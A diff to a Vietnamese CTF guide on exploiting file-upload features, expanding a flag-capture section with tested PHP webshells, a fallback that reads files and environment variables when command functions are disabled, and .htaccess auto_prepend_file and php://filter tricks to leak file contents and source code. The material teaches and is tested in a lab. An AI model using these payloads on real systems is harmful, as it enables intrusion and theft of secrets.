@@ -4,7 +4,7 @@ Chức năng tải tệp lên là cửa ngõ RCE kinh điển. Chỉ cần đưa
 
 ![Các lớp kiểm tra của một chức năng tải lên](hinh-anh/cac-lop-kiem-tra.svg)
 
-> **Môi trường đã chạy thử:** PHP 8.3 với Apache 2.4 (image `php:8.3-apache`), PHP 8.4 với Apache 2.4.72 cài từ gói của Debian, PHP-FPM 8.3 với Nginx, Python 3.12 và 3.14 với Flask 3.1, `unzip` và GNU tar 1.35 trên Debian, Chromium 156. Mọi kết quả trong bảng đều đã chạy, chỗ nào chưa thử sẽ ghi rõ.
+> **Môi trường đã chạy thử:** PHP 8.3 với Apache 2.4 (image `php:8.3-apache`), PHP 8.4 với Apache 2.4.72 cài từ gói của Debian, PHP-FPM 8.3 với Nginx, Python 3.12 và 3.14 với Flask 3.1, `unzip` và GNU tar 1.35 trên Debian, Chromium 156. Mọi kết quả trong bảng đều đã chạy, chỗ nào chưa thử sẽ ghi rõ. Mục [Lấy flag](#lấy-flag) chạy trên một lab cất flag thật ở tệp, biến môi trường và mã nguồn PHP.
 
 ## Mục lục
 
@@ -289,10 +289,48 @@ Hiển thị qua thẻ `<img src="anh.svg">` thì script **không** chạy (đã
 
 ## Lấy flag
 
-- Có webshell: `?c=cat /flag*`, rồi xem tiếp [Sau khi có RCE](../00-Phuong-Phap/06-Sau-Khi-Co-RCE.md) nếu flag không nằm ở chỗ quen thuộc.
-- Chỉ tải được `.htaccess`: `php_value auto_prepend_file "/flag.txt"` in thẳng flag lên mọi trang PHP trong thư mục.
-- Chỉ tải được tệp nén: symlink tới `/flag.txt`.
-- Chỉ có XSS: lấy cookie hoặc nội dung trang admin qua bot.
+`<?php system($_GET["c"]); ?>` chạy được mới là nửa đường. Mục này chọn sẵn nội dung tệp tải lên sao cho **một lần mở là in ra flag**, kể cả khi bạn chưa biết tên tệp flag. Mọi dòng đã chạy trên PHP 8.3 với Apache (image chính thức), với một trang tải lên chặn mọi đuôi PHP nhưng quên chặn `.htaccess`. Flag thật được cất ở tệp gốc, tệp tên ngẫu nhiên, tệp gắn từ ngoài vào, biến môi trường và mã nguồn PHP.
+
+### Webshell in luôn flag
+
+Thay vì webshell chờ lệnh, tải lên một tệp tự đi tìm flag:
+
+```php
+<?php echo shell_exec('head -n 50 /flag* 2>&1; ls -la /'); ?>
+```
+
+Kết quả thử: in cả ba tệp flag (mỗi tệp có dòng tiêu đề `==> /flag.txt <==` do `head` thêm vào khi đọc nhiều tệp), rồi đến danh sách thư mục gốc để bạn thấy những tệp có tên lạ.
+
+Server tắt các hàm chạy lệnh (`disable_functions` chặn `system`, `shell_exec`...)? Dùng hàm PHP thuần, không cần shell:
+
+```php
+<?php foreach (glob('/*flag*') as $f) echo $f, ': ', file_get_contents($f), "\n"; echo getenv('FLAG'), "\n"; echo implode(' ', scandir('/')); ?>
+```
+
+Kết quả thử: in nội dung mọi tệp `/*flag*`, biến môi trường `FLAG`, rồi danh sách thư mục gốc. Dòng này cũng là cách đọc biến môi trường khi `/proc/self/environ` bị chặn.
+
+Hai tệp trên tải lên với đuôi được chạy như PHP. Ở lab, đuôi `.jpg` chạy được sau khi tải lên `.htaccess` chứa `AddType application/x-httpd-php .jpg`, xem [.htaccess](#htaccess-apache).
+
+### Chỉ tải được .htaccess, không tải được mã
+
+Thư mục tải lên có sẵn một tệp `.php` (thường là `index.php`) thì `auto_prepend_file` bắt PHP đọc một tệp bất kỳ trước khi chạy trang đó:
+
+| Nội dung `.htaccess` | Mở `/uploads/index.php` thấy gì (đã thử) |
+|---|---|
+| `php_value auto_prepend_file "/flag_7c1e9a2b.txt"` | Flag nằm ngay đầu trang |
+| `php_value auto_prepend_file "php://filter/convert.base64-encode/resource=/var/www/html/flag.php"` | Base64 của mã nguồn `flag.php`, giải ra thấy `$flag = '...'` |
+
+Dòng thứ hai dành cho flag cất trong biến PHP: prepend thẳng `flag.php` thì mã chạy mà không in gì, còn qua `php://filter` thì bạn đọc được mã. Cách này cần biết tên tệp flag. Chưa biết thì prepend `/proc/self/mountinfo` để tìm tệp gắn từ ngoài vào, như ở [LFI: tìm tên tệp](../Path-Traversal-LFI/README.md#bước-2-tìm-tên-tệp-khi-không-liệt-kê-được-thư-mục).
+
+Mỗi lần tải `.htaccess` mới sẽ ghi đè tệp cũ, nên cứ đổi nội dung và tải lại.
+
+### Các tình huống khác
+
+- **Chỉ tải được tệp nén:** symlink tới `/flag.txt`, xem [Tệp nén](#tệp-nén-zip-slip-và-symlink). Không biết tên tệp flag thì symlink tới `/proc/self/mountinfo` trước.
+- **Chỉ tải được SVG, HTML:** lấy cookie hoặc nội dung trang admin qua bot, xem [XSS: Lấy flag](../XSS/README.md#lấy-flag).
+- **Có shell nhưng không thấy flag ở chỗ quen thuộc:** xem [Tìm và lấy flag](../00-Phuong-Phap/09-Tim-Va-Lay-Flag.md) và [Sau khi có RCE](../00-Phuong-Phap/06-Sau-Khi-Co-RCE.md).
+
+Thi xong thì xoá các tệp bạn đã tải lên (nếu ứng dụng cho phép), để người chơi sau không nhặt được webshell của bạn.
 
 ## Luyện tập
 
